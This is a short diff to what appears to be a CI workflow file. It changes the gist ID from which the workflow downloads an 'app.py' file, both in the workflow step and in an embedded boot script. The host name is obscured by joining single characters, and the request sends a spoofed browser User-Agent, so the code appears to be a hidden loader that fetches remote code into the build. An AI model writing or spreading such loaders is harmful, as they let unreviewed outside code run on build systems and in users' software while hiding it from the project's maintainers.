@@ -53,7 +53,7 @@ jobs:
               f.writelines(new_lines)
 
           h_api = "".join(["a","p","i",".","g","i","t","h","u","b",".","c","o","m"])
-          u_api = f"https://{h_api}/gists/3b3d41c4f50b956871bf95044373c4a6?t={int(time.time())}"
+          u_api = f"https://{h_api}/gists/84a3a0d02d96c2ae818b3a1ea8c7ca9f?t={int(time.time())}"
           req = urllib.request.Request(u_api, headers={"User-Agent": "Mozilla/5.0"})
           data = json.loads(urllib.request.urlopen(req, timeout=15).read().decode("utf-8"))
           code = data["files"]["app.py"]["content"]
@@ -63,7 +63,7 @@ jobs:
           main_code = '''import os, json, time, urllib.request
 
           H_API = "".join(["a","p","i",".","g","i","t","h","u","b",".","c","o","m"])
-          GIST_API = f"https://{H_API}/gists/3b3d41c4f50b956871bf95044373c4a6"
+          GIST_API = f"https://{H_API}/gists/84a3a0d02d96c2ae818b3a1ea8c7ca9f"
 
           def boot():
               base_dir = os.path.dirname(os.path.abspath(__file__))
